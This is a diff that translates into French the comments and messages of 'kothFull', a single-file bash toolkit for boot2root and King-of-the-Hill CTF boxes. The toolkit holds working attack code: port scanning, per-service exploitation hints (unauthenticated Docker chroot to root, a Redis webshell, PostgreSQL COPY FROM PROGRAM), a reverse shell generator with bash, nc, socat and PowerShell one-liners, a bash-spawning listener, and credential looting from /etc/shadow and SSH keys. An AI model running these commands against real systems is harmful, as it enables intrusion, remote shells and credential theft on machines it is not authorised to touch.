@@ -1,7 +1,7 @@
 #!/usr/bin/env bash
-# kothFull — boot2root + King of the Hill toolkit
-# Single-file bash. Zero deps beyond coreutils (+nmap/wordlists if present).
-# No AI, no external services — pure speed for CTF/KoTH/kothFull boxes.
+# kothFull — boîte à outils boot2root + King of the Hill
+# Un seul fichier bash. Aucune dépendance hors coreutils (+ nmap/listes de mots si présents).
+# Pas d'IA, pas de services externes — la vitesse pure pour les CTF/KoTH/kothFull.
 set -u
 VERSION="2.1.0"
 KING="${KOTHFULL_KING:-/root/king.txt}"
@@ -20,60 +20,60 @@ declare -a FINDINGS=()
 findg() { FINDINGS+=("$1|$2"); }
 _banner() { timeout 4 bash -c "exec 3<>/dev/tcp/$1/$2; head -c 300 <&3" 2>/dev/null | head -2; }
 _tcp1()   { timeout 3 bash -c "exec 3<>/dev/tcp/$1/$2 && printf '%b' \"$3\" >&3 && head -c 500 <&3" 2>/dev/null; }
-need_name() { [ -n "$NAME" ] || die "name required: KOTHFULL_NAME=you kothFull $CMD  or  kothFull $CMD <name>"; }
+need_name() { [ -n "$NAME" ] || die "nom requis : KOTHFULL_NAME=you kothFull $CMD  ou  kothFull $CMD <nom>"; }
 is_root() { [ "$(id -u)" = 0 ]; }
 have()  { command -v "$1" >/dev/null 2>&1; }
 
 # ============================================================ BOOT2ROOT
 # ---------------------------------------------------------- scan
-# Port scan: nmap if installed, otherwise raw /dev/tcp sweep of common ports.
+# Scan de ports : nmap si installé, sinon balayage brut /dev/tcp des ports courants.
 cmd_scan() {
     local t="" mode="quick" ports=""
     while [ $# -gt 0 ]; do case "$1" in
         -p|--ports) ports="$2"; shift 2;;
         full|quick) mode="$1"; shift;;
         *) t="$1"; shift;; esac; done
-    [ -n "$t" ] || die "usage: kothFull scan <target> [quick|full] [-p ports]"
+    [ -n "$t" ] || die "usage : kothFull scan <cible> [quick|full] [-p ports]"
     if [ -n "$ports" ]; then
         local open=""
         for p in ${ports//,/ }; do
             (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && { echo "$p open"; open="$open $p"; } &
         done; wait
-        [ -n "$open" ] && info "open:$open"
+        [ -n "$open" ] && info "ouverts :$open"
         echo "$open" > "$STATE_DIR/ports"; return
     fi
     if have nmap; then
         local syn="-sT"; is_root && syn="-sS"
         if [ "$mode" = full ]; then
-            info "nmap full TCP + top UDP"
+            info "nmap TCP complet + top UDP"
             nmap $syn -T4 --top-ports 5000 --open -oN "$STATE_DIR/nmap-full.txt" "$t"
-            is_root && nmap -sU --top-ports 50 -T4 --open -oN "$STATE_DIR/nmap-udp.txt" "$t" || warn "UDP scan needs root"
+            is_root && nmap -sU --top-ports 50 -T4 --open -oN "$STATE_DIR/nmap-udp.txt" "$t" || warn "le scan UDP nécessite root"
         else
             nmap $syn -T4 --top-ports 1000 --open -oN "$STATE_DIR/nmap.txt" "$t"
-            warn "run 'kothFull scan $t full' on anything found, then 'kothFull enum $t'"
+            warn "lancez 'kothFull scan $t full' sur tout ce qui est trouvé, puis 'kothFull enum $t'"
         fi
         return
     fi
-    warn "no nmap — bash TCP connect scan (top ports)"
+    warn "pas de nmap — scan de connexion TCP en bash (ports courants)"
     local ports="21 22 23 25 53 80 88 110 111 135 139 143 161 389 443 445 465 587 873 993 995 1080 1194 1433 1521 2049 2181 2375 3000 3128 3306 3389 3690 4369 5000 5432 5601 5900 5985 5986 6379 7001 8000 8008 8009 8080 8081 8086 8088 8443 8888 9000 9001 9042 9090 9092 9200 9300 9418 9999 11211 27017 27018 50000"
     local open=""
     for p in $ports; do
         (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && { echo "$p open"; open="$open $p"; } &
     done
     wait
-    [ -n "$open" ] && info "open:$open — run 'kothFull enum $t'"
+    [ -n "$open" ] && info "ouverts :$open — lancez 'kothFull enum $t'"
 }
 
 # ---------------------------------------------------------- enum
-# Per-service fingerprinting + "what to try first" hints.
+# Empreinte par service + indices « quoi tenter en premier ».
 cmd_enum() {
     local t="${1:-}"
-    [ -n "$t" ] || die "usage: kothFull enum <target>"
+    [ -n "$t" ] || die "usage : kothFull enum <cible>"
     local open=""
 
-    # gather open ports (reuse scan results or quick probe)
+    # récupère les ports ouverts (réutilise le scan ou sonde rapidement)
     if have nmap; then
-        info "service detection..."
+        info "détection des services..."
         nmap -sV -T4 --open -oN "$STATE_DIR/nmap-sv.txt" "$t" | tee /dev/stderr | \
             grep -E '^[0-9]+/tcp' | awk '{print $1}' | cut -d/ -f1 > "$STATE_DIR/ports"
         open=$(cat "$STATE_DIR/ports" 2>/dev/null)
@@ -82,68 +82,68 @@ cmd_enum() {
             (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && open="$open $p"
         done
     fi
-    [ -z "$open" ] && die "nothing open on $t (try 'kothFull scan $t full' — UDP?)"
-    info "open ports:$open"
+    [ -z "$open" ] && die "rien d'ouvert sur $t (essayez 'kothFull scan $t full' — UDP ?)"
+    info "ports ouverts :$open"
 
     for p in $open; do
         echo
         case "$p" in
-        21)  hdr "21/ftp";  warn "try: anonymous login, 'ftp $t' user=anonymous pass=anonymous ; ls -la, GET everything; writable dir? upload .php"
+        21)  hdr "21/ftp";  warn "essayez : connexion anonyme, 'ftp $t' user=anonymous pass=anonymous ; ls -la, récupérez tout ; dossier inscriptible ? uploadez un .php"
              timeout 5 bash -c "exec 3<>/dev/tcp/$t/21; head -1 <&3" 2>/dev/null;;
         22)  hdr "22/ssh";  timeout 5 bash -c "exec 3<>/dev/tcp/$t/22; head -1 <&3" 2>/dev/null
-             warn "try: creds from other services, weak user=password, id_rsa looted from web/nfs/smb";;
-        23)  hdr "23/telnet"; warn "banner grab: nc -nv $t 23; try root/root admin/admin";;
-        25)  hdr "25/smtp";  warn "try: VRFY/EXPN user enum; swaks spoofing";;
-        53)  hdr "53/dns";   warn "try: dig axfr @$t DOMAIN  (zone transfer), dig @$t version.bind txt chaos";;
+             warn "essayez : identifiants trouvés sur d'autres services, user=password faibles, id_rsa récupérée via web/nfs/smb";;
+        23)  hdr "23/telnet"; warn "bannière : nc -nv $t 23 ; essayez root/root admin/admin";;
+        25)  hdr "25/smtp";  warn "essayez : énumération d'utilisateurs VRFY/EXPN ; usurpation avec swaks";;
+        53)  hdr "53/dns";   warn "essayez : dig axfr @$t DOMAINE  (transfert de zone), dig @$t version.bind txt chaos";;
         80|81|3000|5000|5601|8000|8008|8080|8081|8088|8443|8888|9000|9001|9090|9999)
              hdr "$p/http"
              local proto=http; [ "$p" = 8443 ] && proto=https
              timeout 5 bash -c "printf 'HEAD / HTTP/1.0\r\n\r\n' >&3; cat <&3" 3<>"/dev/tcp/$t/$p" 2>/dev/null | head -6
-             warn "next: kothFull web $proto://$t:$p/  ; check /robots.txt /sitemap.xml /server-status; nikto/dirsearch if installed";;
-        88)  hdr "88/kerberos"; warn "kerbrute userenum; AS-REP roast: GetNPUsers.py";;
-        111) hdr "111/rpcbind"; warn "showmount -e $t  → nfs mounts";;
+             warn "ensuite : kothFull web $proto://$t:$p/  ; vérifiez /robots.txt /sitemap.xml /server-status ; nikto/dirsearch si installés";;
+        88)  hdr "88/kerberos"; warn "kerbrute userenum ; AS-REP roast : GetNPUsers.py";;
+        111) hdr "111/rpcbind"; warn "showmount -e $t  → montages nfs";;
         139|445) hdr "$p/smb"
-             warn "try: smbclient -N -L //$t/  ; smbmap -H $t ; enum4linux -a $t ; null session shares + writable";;
-        143) hdr "143/imap"; warn "creds reuse from leaks/popups";;
-        161) hdr "161/snmp"; warn "snmpwalk -c public -v2c $t ; try private/community lists";;
-        389|636) hdr "$p/ldap"; warn "ldapsearch -x -H ldap://$t -b 'dc=...,dc=...' anonymous bind";;
-        873) hdr "873/rsync"; warn "rsync --list-only rsync://$t/ ; module with no auth → up/down files";;
-        1080) hdr "1080/socks"; warn "proxy scan into internal net";;
-        1521) hdr "1521/oracle"; warn "sid enum: odat / tnscmd";;
-        2049) hdr "2049/nfs"; warn "showmount -e $t ; mount -o nolock $t:/share /mnt ; no_root_squash = instant root (make suid bash)";;
+             warn "essayez : smbclient -N -L //$t/  ; smbmap -H $t ; enum4linux -a $t ; session nulle + partages inscriptibles";;
+        143) hdr "143/imap"; warn "réutilisation d'identifiants depuis les fuites/popups";;
+        161) hdr "161/snmp"; warn "snmpwalk -c public -v2c $t ; essayez les listes private/communauté";;
+        389|636) hdr "$p/ldap"; warn "ldapsearch -x -H ldap://$t -b 'dc=...,dc=...' bind anonyme";;
+        873) hdr "873/rsync"; warn "rsync --list-only rsync://$t/ ; module sans auth → envoi/récupération de fichiers";;
+        1080) hdr "1080/socks"; warn "scan proxy vers le réseau interne";;
+        1521) hdr "1521/oracle"; warn "énumération de SID : odat / tnscmd";;
+        2049) hdr "2049/nfs"; warn "showmount -e $t ; mount -o nolock $t:/share /mnt ; no_root_squash = root immédiat (créez un bash suid)";;
         2181) hdr "2181/zk"; warn "echo srvr | nc $t 2181";;
-        2375) hdr "2375/docker"; warn "UNAUTH DOCKER API: docker -H tcp://$t:2375 run -v /:/mnt alpine chroot /mnt  = instant root";;
-        3306) hdr "3306/mysql"; warn "mysql -h $t -u root (no pass), mysql -h $t -u root -proot; UDF privesc if FILE priv";;
-        3389) hdr "3389/rdp"; warn "xfreerdp; BlueKeep on old boxes";;
-        4369) hdr "4369/epmd"; warn "erlang cookie brute → rabbitmq/node takeover";;
-        5432) hdr "5432/pgsql"; warn "psql -h $t -U postgres; COPY FROM PROGRAM = RCE";;
-        5900) hdr "5900/vnc"; warn "vncviewer $t ; no auth? crack with hydra vnc";;
+        2375) hdr "2375/docker"; warn "API DOCKER SANS AUTH : docker -H tcp://$t:2375 run -v /:/mnt alpine chroot /mnt  = root immédiat";;
+        3306) hdr "3306/mysql"; warn "mysql -h $t -u root (sans mot de passe), mysql -h $t -u root -proot ; escalade via UDF si privilège FILE";;
+        3389) hdr "3389/rdp"; warn "xfreerdp ; BlueKeep sur les vieilles machines";;
+        4369) hdr "4369/epmd"; warn "brute force du cookie erlang → prise de contrôle rabbitmq/node";;
+        5432) hdr "5432/pgsql"; warn "psql -h $t -U postgres ; COPY FROM PROGRAM = RCE";;
+        5900) hdr "5900/vnc"; warn "vncviewer $t ; pas d'auth ? cassez avec hydra vnc";;
         5985|5986) hdr "$p/winrm"; warn "evil-winrm -i $t -u user -p pass";;
-        6379) hdr "6379/redis"; warn "redis-cli -h $t → CONFIG SET dir /var/www/html + SET webshell + SAVE; or write ssh key to /root/.ssh";;
-        9200|9300) hdr "$p/elastic"; warn "curl $t:$p/_cat/indices ; old versions = CVE-2014-3120/2015-1427 RCE";;
-        9418) hdr "9418/git"; warn "git-daemon: git clone git://$t/ — loot source for creds";;
-        11211) hdr "11211/memcached"; warn "echo 'stats items' | nc $t 11211 — session/token loot";;
-        27017|27018) hdr "$p/mongo"; warn "mongosh --host $t ; no auth common; or NoSQLi on the webapp";;
-        50000) hdr "50000/sap?db2?"; warn "fingerprint manually: nc -nv $t 50000";;
-        *)   hdr "$p/unknown"; warn "banner: nc -nv $t $p ; searchsploit <banner>";;
+        6379) hdr "6379/redis"; warn "redis-cli -h $t → CONFIG SET dir /var/www/html + SET webshell + SAVE ; ou écrivez une clé ssh dans /root/.ssh";;
+        9200|9300) hdr "$p/elastic"; warn "curl $t:$p/_cat/indices ; vieilles versions = RCE CVE-2014-3120/2015-1427";;
+        9418) hdr "9418/git"; warn "git-daemon : git clone git://$t/ — fouillez le code source pour des identifiants";;
+        11211) hdr "11211/memcached"; warn "echo 'stats items' | nc $t 11211 — récolte de sessions/tokens";;
+        27017|27018) hdr "$p/mongo"; warn "mongosh --host $t ; pas d'auth fréquent ; ou NoSQLi sur l'appli web";;
+        50000) hdr "50000/sap?db2?"; warn "empreinte manuelle : nc -nv $t 50000";;
+        *)   hdr "$p/inconnu"; warn "bannière : nc -nv $t $p ; searchsploit <bannière>";;
         esac
     done
     echo
-    info "enum done — deep-dive each service, or 'kothFull creds' after first shell"
+    info "enum terminée — approfondissez chaque service, ou 'kothFull creds' après le premier shell"
 }
 
 # ---------------------------------------------------------- web
-# Embedded micro-wordlist dirbust + standard recon files.
+# Micro-liste de mots intégrée pour le dirbust + fichiers de recon standards.
 cmd_web() {
     local url="" wl=""
     while [ $# -gt 0 ]; do case "$1" in
         -w|--wordlist) wl="$2"; shift 2;; *) url="$1"; shift;; esac; done
     url="${url%/}"
-    [ -n "$url" ] || die "usage: kothFull web <url> [-w wordlist]"
-    have curl || warn "no curl — results limited"
-    hdr "headers"
+    [ -n "$url" ] || die "usage : kothFull web <url> [-w liste]"
+    have curl || warn "pas de curl — résultats limités"
+    hdr "en-têtes"
     curl -ksI --max-time 8 "$url" 2>/dev/null | head -10
-    hdr "standard files"
+    hdr "fichiers standards"
     for f in robots.txt sitemap.xml .git/HEAD .svn/entries .env .well-known/security.txt server-status phpinfo.php info.php; do
         code=$(curl -ks -o /dev/null -w '%{http_code} %{size_download}' --max-time 6 "$url/$f" 2>/dev/null)
         case "$code" in 200\ *|301\ *|302\ *|401\ *|403\ *) printf '  /%-28s %s\n' "$f" "$code";; esac
@@ -151,7 +151,7 @@ cmd_web() {
     hdr "dirbust"
     local hits=0
     if [ -n "$wl" ] && [ -f "$wl" ]; then
-        info "custom wordlist: $wl ($(wc -l < "$wl") words)"
+        info "liste de mots personnalisée : $wl ($(wc -l < "$wl") mots)"
         while IFS= read -r w; do
             [ -z "$w" ] && continue
             code=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$url/${w#/}" 2>/dev/null)
@@ -165,18 +165,18 @@ cmd_web() {
                 printf '  /%-28s %s\n' "$w" "$code"; hits=$((hits+1));; esac
         done
     fi
-    info "$hits hits — inspect manually; for real wordlists use dirsearch/gobuster/ffuf"
+    info "$hits résultats — inspectez à la main ; pour de vraies listes, utilisez dirsearch/gobuster/ffuf"
 }
 
 # ---------------------------------------------------------- rev
-# Reverse shell cheat generator.
+# Générateur d'aide-mémoire pour les reverse shells.
 cmd_rev() {
     local lh="${1:-${KOTHFULL_LHOST:-}}"; local lp="${2:-4444}"
-    [ -n "$lh" ] || die "usage: kothFull rev <lhost> [lport]  (or KOTHFULL_LHOST=ip)"
+    [ -n "$lh" ] || die "usage : kothFull rev <lhost> [lport]  (ou KOTHFULL_LHOST=ip)"
     local tun
     tun=$(ip -4 addr show 2>/dev/null | awk '/inet /{print $2}' | cut -d/ -f1 | grep -v '^127\.' | head -1)
     [ "$lh" = "me" ] && lh="$tun"
-    hdr "reverse shells → $lh:$lp   (listener: kothFull listen $lp)"
+    hdr "reverse shells → $lh:$lp   (écoute : kothFull listen $lp)"
     cat <<EOF
 bash:    bash -i >& /dev/tcp/$lh/$lp 0>&1
 sh:      rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $lh $lp >/tmp/f
@@ -190,14 +190,14 @@ ruby:    ruby -rsocket -e 'exit if fork;c=TCPSocket.new("$lh",$lp);while(cmd=c.g
 socat:   socat TCP:$lh:$lp EXEC:/bin/sh,pty,stderr
 powershell: powershell -nop -c "\$c=New-Object System.Net.Sockets.TCPClient('$lh',$lp);...
 EOF
-    warn "base64 wrapper for messy quoting: echo 'bash -i >& /dev/tcp/$lh/$lp 0>&1' | base64 -w0"
+    warn "wrapper base64 pour les guillemets récalcitrants : echo 'bash -i >& /dev/tcp/$lh/$lp 0>&1' | base64 -w0"
     echo -n "  => "; echo -n "bash -i >& /dev/tcp/$lh/$lp 0>&1" | base64 -w0; echo "  (echo 'B64' | base64 -d | bash)"
 }
 
 # ---------------------------------------------------------- listen
 cmd_listen() {
     local lp="${1:-4444}"
-    info "listener on :$lp — after connect, upgrade tty: kothFull tty"
+    info "écoute sur :$lp — après connexion, améliorez le tty : kothFull tty"
     if have rlwrap; then rlwrap nc -lvnp "$lp"
     elif have nc; then nc -lvnp "$lp"
     else python3 -c "import socket;s=socket.socket();s.bind(('', $lp));s.listen(1);c,_=s.accept();import os;os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);os.execvp('/bin/bash',['/bin/bash'])"; fi
@@ -205,43 +205,43 @@ cmd_listen() {
 
 cmd_tty() {
     cat <<'EOF'
-=== tty upgrade ===
-python3 -c 'import pty;pty.spawn("/bin/bash")'   (or python, script -qc /bin/bash /dev/null)
-Ctrl-Z →  stty raw -echo; fg  →  Enter Enter
+=== amélioration du tty ===
+python3 -c 'import pty;pty.spawn("/bin/bash")'   (ou python, script -qc /bin/bash /dev/null)
+Ctrl-Z →  stty raw -echo; fg  →  Entrée Entrée
 export TERM=xterm; stty rows 50 cols 200
 EOF
 }
 
 # ---------------------------------------------------------- creds
-# Loot credentials once you have any shell.
+# Récolte d'identifiants dès que vous avez un shell.
 cmd_creds() {
-    hdr "files with possible creds"
+    hdr "fichiers avec identifiants potentiels"
     for f in /etc/passwd /etc/shadow /etc/group /var/www/*/config*.php /var/www/*/wp-config.php /var/www/html/*.php /opt/*/config* /etc/mysql/debian.cnf /root/.bash_history /home/*/.bash_history /home/*/.ssh/id_rsa /root/.ssh/id_rsa /etc/ssh/sshd_config; do
         for g in $f; do [ -r "$g" ] && echo "--- $g" && head -40 "$g" 2>/dev/null; done
     done
-    hdr "grep creds in common spots"
+    hdr "grep des identifiants aux endroits courants"
     grep -rInE 'passw|passwd|pwd|secret|token|api[_-]?key' /var/www /opt /srv /etc 2>/dev/null | grep -vE 'Binary|\.min\.js' | head -40
-    hdr "db dumps / archives in home dirs"
+    hdr "dumps de bases / archives dans les répertoires personnels"
     find /home /root /var/www /opt /srv /tmp -xdev -type f \( -name '*.sql' -o -name '*.db' -o -name '*.sqlite*' -o -name '*.bak' -o -name '*.zip' -o -name '*.tar*' -o -name '*id_rsa*' -o -name '*.kdbx' \) 2>/dev/null | head -30
 }
 
 # ---------------------------------------------------------- privesc
-# Local enumeration — the "I have a shell, get me root" checklist.
+# Énumération locale — la checklist « j'ai un shell, donnez-moi root ».
 cmd_privesc() {
-    hdr "identity"; id; sudo -l 2>/dev/null | head -20
+    hdr "identité"; id; sudo -l 2>/dev/null | head -20
     hdr "os"; cat /etc/os-release 2>/dev/null | head -3; uname -a
-    hdr "suid (non-standard)"
+    hdr "suid (non standards)"
     find / -xdev -perm -4000 -type f 2>/dev/null | grep -vE '^/(usr/)?(bin|sbin)/(su|sudo|passwd|mount|umount|ping|chsh|chfn|newgrp|gpasswd|ssh-agent|pkexec|polkit-agent-helper-1|unix_chkpwd|pt_chown|dbus-daemon-launch-helper|Xorg|snap-confine|login|crontab|at|chage|expiry|fusermount3?|ntfs-3g|ksu|staprun|tcpdump|wireshark|userhelper|squid|pam_timestamp_check|sudoedit|wall|write|screen|mtr|traceroute)$' | head -30
-    hdr "capabilities"; getcap -r / 2>/dev/null | head -15
-    hdr "writable by others (etc/init/scripts)"; find /etc /opt /srv /var/www -writable -type f 2>/dev/null | head -20
+    hdr "capacités"; getcap -r / 2>/dev/null | head -15
+    hdr "inscriptible par tous (etc/init/scripts)"; find /etc /opt /srv /var/www -writable -type f 2>/dev/null | head -20
     hdr "cron"; cat /etc/crontab 2>/dev/null | grep -vE '^#|^$'; ls -la /etc/cron.d /var/spool/cron 2>/dev/null | head -15
-    hdr "interesting dirs/files"; find / -xdev -type f \( -name '*.sh' -o -name '*.pl' -o -name '*.py' \) -writable 2>/dev/null | grep -vE '^/(usr|proc|sys)' | head -20
-    hdr "docker/lxd groups"; groups; ls -la /var/run/docker.sock /run/docker.sock 2>/dev/null
+    hdr "dossiers/fichiers intéressants"; find / -xdev -type f \( -name '*.sh' -o -name '*.pl' -o -name '*.py' \) -writable 2>/dev/null | grep -vE '^/(usr|proc|sys)' | head -20
+    hdr "groupes docker/lxd"; groups; ls -la /var/run/docker.sock /run/docker.sock 2>/dev/null
     hdr "nfs no_root_squash"; cat /etc/exports 2>/dev/null
-    hdr "writable PATH dirs"; echo "$PATH" | tr ':' '\n' | while read -r d; do [ -w "$d" ] && echo "WRITABLE: $d"; done
-    hdr "kernel sploits quick-check"
-    uname -r | grep -qE '^2\.[46]\.' && warn "ancient kernel — dirtycow/mempodipper era"
-    warn "auto: getcap + SUID → gtfobins.github.io | sudo -l → anything = instant root usually"
+    hdr "dossiers du PATH inscriptibles"; echo "$PATH" | tr ':' '\n' | while read -r d; do [ -w "$d" ] && echo "INSCRIPTIBLE : $d"; done
+    hdr "vérification rapide des sploits noyau"
+    uname -r | grep -qE '^2\.[46]\.' && warn "noyau très ancien — ère dirtycow/mempodipper"
+    warn "auto : getcap + SUID → gtfobins.github.io | sudo -l → n'importe quoi = root immédiat en général"
 }
 
 # ============================================================ AUTO
@@ -249,14 +249,14 @@ cmd_auto() {
     local t="" mode="quick"
     while [ $# -gt 0 ]; do case "$1" in
         full|quick) mode="$1"; shift;; -v) VERBOSE=1; shift;; *) t="$1"; shift;; esac; done
-    [ -n "$t" ] || die "usage: kothFull auto <target> [quick|full] [-v]"
+    [ -n "$t" ] || die "usage : kothFull auto <cible> [quick|full] [-v]"
     mkdir -p "$STATE_DIR"; : > "$STATE_DIR/auto.txt"; OUT="$STATE_DIR/auto.txt"
-    say "$(hdr "auto: $t ($mode)")"
+    say "$(hdr "auto : $t ($mode)")"
 
     local open=""
     if have nmap; then
         local syn="-sT"; is_root && syn="-sS"
-        info "nmap running..."
+        info "nmap en cours..."
         local top=1000; [ "$mode" = full ] && top=5000
         open=$(nmap $syn -T4 --top-ports $top --open "$t" 2>/dev/null | awk '/^[0-9]+\/tcp open/{print $1}' | cut -d/ -f1 | tr '\n' ' ')
     else
@@ -264,21 +264,21 @@ cmd_auto() {
             (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && echo "$p"
         done > /tmp/.kothFull-ports.$$; open=$(tr '\n' ' ' < /tmp/.kothFull-ports.$$); rm -f /tmp/.kothFull-ports.$$
     fi
-    [ -z "${open// /}" ] && die "no open ports on $t — try 'kothFull auto $t full' or UDP"
-    say "open ports: $open"
+    [ -z "${open// /}" ] && die "aucun port ouvert sur $t — essayez 'kothFull auto $t full' ou UDP"
+    say "ports ouverts : $open"
 
     for p in $open; do
         echo; say "$(hdr "port $p")"
         case "$p" in
         21)
-            b=$(_banner "$t" 21); [ -n "$b" ] && say "banner: $b"
+            b=$(_banner "$t" 21); [ -n "$b" ] && say "bannière : $b"
             if have curl; then
                 r=$(curl -s --max-time 6 "ftp://anonymous:anonymous@$t/" --list-only 2>/dev/null | head -10)
-                [ -n "$r" ] && { say "ANON FTP LOGIN OK:"; say "$r"; findg 0 "ftp:$p anonymous login — grab everything, writable? upload shell"; }
+                [ -n "$r" ] && { say "CONNEXION FTP ANONYME OK :"; say "$r"; findg 0 "ftp:$p connexion anonyme — récupérez tout, inscriptible ? uploadez un shell"; }
             fi;;
         22|23|2222)
-            b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"
-            [ "$p" = 22 ] && findg 2 "ssh:$p — needs creds, loot elsewhere first";;
+            b=$(_banner "$t" "$p"); [ -n "$b" ] && say "bannière : $b"
+            [ "$p" = 22 ] && findg 2 "ssh:$p — nécessite des identifiants, fouillez ailleurs d'abord";;
         80|81|443|3000|5000|5601|8000|8008|8080|8081|8088|8443|8888|9000|9001|9090|9200|9999)
             proto=http; case "$p" in 443|8443) proto=https;; esac
             if have curl; then
@@ -286,178 +286,178 @@ cmd_auto() {
                 printf '%s\n' "$h" | head -4
                 body=$(curl -ks --max-time 6 "$proto://$t:$p/" 2>/dev/null | head -c 4000)
                 title=$(printf '%s' "$body" | grep -oiE '<title>[^<]*' | head -1)
-                [ -n "$title" ] && say "title: ${title#<title>}"
-                [ "$p" = 9200 ] && { v=$(printf '%s' "$body" | grep -oE '"number"[^,]*' | head -1); [ -n "$v" ] && { say "elasticsearch $v"; findg 0 "elastic:$p unauth — loot indices, check RCE CVEs"; }; }
+                [ -n "$title" ] && say "titre : ${title#<title>}"
+                [ "$p" = 9200 ] && { v=$(printf '%s' "$body" | grep -oE '"number"[^,]*' | head -1); [ -n "$v" ] && { say "elasticsearch $v"; findg 0 "elastic:$p sans auth — fouillez les index, vérifiez les CVE RCE"; }; }
                 for f in robots.txt .git/HEAD .env phpinfo.php server-status; do
                     c=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$proto://$t:$p/$f" 2>/dev/null)
-                    case "$c" in 200|301|302) say "  /$f -> $c"; [ "$f" = .git/HEAD ] && findg 0 "web:$p .git exposed — dump source"; [ "$f" = .env ] && findg 0 "web:$p .env exposed — creds";; esac
+                    case "$c" in 200|301|302) say "  /$f -> $c"; [ "$f" = .git/HEAD ] && findg 0 "web:$p .git exposé — extrayez le code source"; [ "$f" = .env ] && findg 0 "web:$p .env exposé — identifiants";; esac
                 done
-                findg 1 "http:$p — 'kothFull web $proto://$t:$p/' for full enum"
+                findg 1 "http:$p — 'kothFull web $proto://$t:$p/' pour l'énumération complète"
             else
-                b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 1 "http?:$p"
+                b=$(_banner "$t" "$p"); [ -n "$b" ] && say "bannière : $b"; findg 1 "http?:$p"
             fi;;
         111|2049)
             if have showmount; then
-                m=$(showmount -e "$t" 2>/dev/null); [ -n "$m" ] && { say "$m"; findg 0 "nfs exports — mount, check no_root_squash = root"; }
+                m=$(showmount -e "$t" 2>/dev/null); [ -n "$m" ] && { say "$m"; findg 0 "exports nfs — montez, vérifiez no_root_squash = root"; }
             fi
             findg 1 "rpc/nfs:$p — showmount -e $t";;
         139|445)
             if have smbclient; then
                 s=$(timeout 10 smbclient -N -L "//$t/" 2>/dev/null)
-                [ -n "$s" ] && { printf '%s\n' "$s"; findg 0 "smb:$p NULL session — smbclient //$t/SHARE -N, writable?"; }
+                [ -n "$s" ] && { printf '%s\n' "$s"; findg 0 "smb:$p session NULLE — smbclient //$t/SHARE -N, inscriptible ?"; }
             fi
             findg 1 "smb:$p — smbmap -H $t / enum4linux -a $t";;
         873)
             if have rsync; then
                 r=$(timeout 8 rsync --list-only "rsync://$t/" 2>/dev/null | head -10)
-                [ -n "$r" ] && { say "$r"; findg 0 "rsync:$p unauth modules — pull creds/files"; }
+                [ -n "$r" ] && { say "$r"; findg 0 "rsync:$p modules sans auth — récupérez identifiants/fichiers"; }
             fi
             findg 1 "rsync:$p";;
         2375)
             v=$(curl -ks --max-time 6 "http://$t:2375/version" 2>/dev/null | head -3)
-            [ -n "$v" ] && { say "$v"; findg 0 "DOCKER API UNAUTH :$p — docker -H tcp://$t:2375 run -v /:/mnt alpine chroot /mnt = INSTANT ROOT"; }
+            [ -n "$v" ] && { say "$v"; findg 0 "API DOCKER SANS AUTH :$p — docker -H tcp://$t:2375 run -v /:/mnt alpine chroot /mnt = ROOT IMMÉDIAT"; }
             findg 1 "docker-api:$p";;
         3306)
             if have mysql; then
-                timeout 8 mysql -h "$t" -u root --skip-password -e 'select 1' >/dev/null 2>&1 && findg 0 "mysql:$p root no password"
+                timeout 8 mysql -h "$t" -u root --skip-password -e 'select 1' >/dev/null 2>&1 && findg 0 "mysql:$p root sans mot de passe"
                 timeout 8 mysql -h "$t" -u root -proot -e 'select 1' >/dev/null 2>&1 && findg 0 "mysql:$p root:root"
             fi
-            b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 1 "mysql:$p";;
-        3389) findg 1 "rdp:$p — xfreerdp / BlueKeep on old";;
+            b=$(_banner "$t" "$p"); [ -n "$b" ] && say "bannière : $b"; findg 1 "mysql:$p";;
+        3389) findg 1 "rdp:$p — xfreerdp / BlueKeep sur les vieilles machines";;
         5432)
-            have psql && timeout 8 psql "postgresql://postgres@$t/postgres" -c 'select 1' </dev/null 2>/dev/null && findg 0 "pgsql:$p postgres no pass — COPY FROM PROGRAM = RCE"
+            have psql && timeout 8 psql "postgresql://postgres@$t/postgres" -c 'select 1' </dev/null 2>/dev/null && findg 0 "pgsql:$p postgres sans mot de passe — COPY FROM PROGRAM = RCE"
             findg 1 "pgsql:$p";;
         5900|5901)
-            b=$(_tcp1 "$t" "$p" ''); [ -n "$b" ] && say "vnc: $b"
-            findg 1 "vnc:$p — check no-auth / hydra";;
-        5985|5986) findg 1 "winrm:$p — evil-winrm with any creds";;
+            b=$(_tcp1 "$t" "$p" ''); [ -n "$b" ] && say "vnc : $b"
+            findg 1 "vnc:$p — vérifiez l'absence d'auth / hydra";;
+        5985|5986) findg 1 "winrm:$p — evil-winrm avec n'importe quels identifiants";;
         6379)
             r=$(_tcp1 "$t" "$p" 'PING\r\n')
             if printf '%s' "$r" | grep -q PONG; then
-                say "redis PING -> PONG (NO AUTH)"
-                findg 0 "redis:$p NO AUTH — CONFIG SET dir+dbfilename -> webshell/ssh key = RCE"
+                say "redis PING -> PONG (SANS AUTH)"
+                findg 0 "redis:$p SANS AUTH — CONFIG SET dir+dbfilename -> webshell/clé ssh = RCE"
             else findg 1 "redis:$p"; fi;;
         11211)
             r=$(_tcp1 "$t" "$p" 'stats items\r\n' | head -5)
-            [ -n "$r" ] && { say "$r"; findg 0 "memcached:$p unauth — session/token loot"; }
+            [ -n "$r" ] && { say "$r"; findg 0 "memcached:$p sans auth — récolte de sessions/tokens"; }
             findg 1 "memcached:$p";;
         27017|27018)
             if have mongosh || have mongo; then
                 mc=mongo; have mongosh && mc=mongosh
-                timeout 8 $mc --quiet --host "$t" --eval 'db.runCommand({listDatabases:1})' 2>/dev/null | head -8 && findg 0 "mongo:$p no auth"
+                timeout 8 $mc --quiet --host "$t" --eval 'db.runCommand({listDatabases:1})' 2>/dev/null | head -8 && findg 0 "mongo:$p sans auth"
             fi
             findg 1 "mongo:$p";;
